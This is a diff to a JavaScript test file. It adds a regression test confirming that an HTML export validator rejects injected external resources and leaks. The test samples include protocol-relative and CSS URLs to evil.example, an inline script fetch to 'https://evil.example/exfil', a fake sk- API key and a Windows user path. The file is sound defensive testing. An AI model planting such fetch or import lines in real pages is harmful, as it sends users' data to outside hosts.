@@ -73,3 +73,35 @@ test("validateExportArtifact rejects external assets, local user paths, private 
   assert.equal(tokenLeak.ok, false);
   assert.ok(tokenLeak.errors.some(e => e.code === "CREDENTIAL_LEAK"));
 });
+
+test("M3 regression: catches protocol-relative URLs, CSS @import/url(), inline script fetch(), legacy sk- keys, JSON-escaped Windows paths, and verifies Studio CSP", () => {
+  const spec = JSON.parse(readFileSync(resolve(root, "examples/specs/gear-pair.spec.json"), "utf8"));
+  const baseHtml = compileSpecToStudio(spec);
+
+  // Dual-view / Spec exports carry CSP with connect-src 'none'
+  assert.match(baseHtml, /Content-Security-Policy[^>]*connect-src\s+'none'/i);
+
+  const protoRel = validateExportArtifact(baseHtml.replace("</body>", '<img src="//evil.example/p.png"></body>'));
+  assert.equal(protoRel.ok, false);
+  assert.equal(protoRel.offlineSafe, false);
+
+  const cssImport = validateExportArtifact(baseHtml.replace("</head>", '<style>@import url(https://evil.example/a.css);</style></head>'));
+  assert.equal(cssImport.ok, false);
+  assert.equal(cssImport.offlineSafe, false);
+
+  const cssUrl = validateExportArtifact(baseHtml.replace("</head>", '<style>body{background:url(//evil.example/bg.png)}</style></head>'));
+  assert.equal(cssUrl.ok, false);
+  assert.equal(cssUrl.offlineSafe, false);
+
+  const scriptFetch = validateExportArtifact(baseHtml.replace("</body>", '<script>fetch("https://evil.example/exfil")</script></body>'));
+  assert.equal(scriptFetch.ok, false);
+  assert.equal(scriptFetch.offlineSafe, false);
+
+  const legacySk = validateExportArtifact(baseHtml.replace("</body>", `<!-- sk-${"a".repeat(48)} --></body>`));
+  assert.equal(legacySk.ok, false);
+  assert.ok(legacySk.errors.some(e => e.code === "CREDENTIAL_LEAK"));
+
+  const escapedWinPath = validateExportArtifact(baseHtml.replace("</body>", '<!-- "C:\\\\Users\\\\alice\\\\repo\\\\secret.ts" --></body>'));
+  assert.equal(escapedWinPath.ok, false);
+  assert.ok(escapedWinPath.errors.some(e => e.code === "LOCAL_PATH_LEAK"));
+});
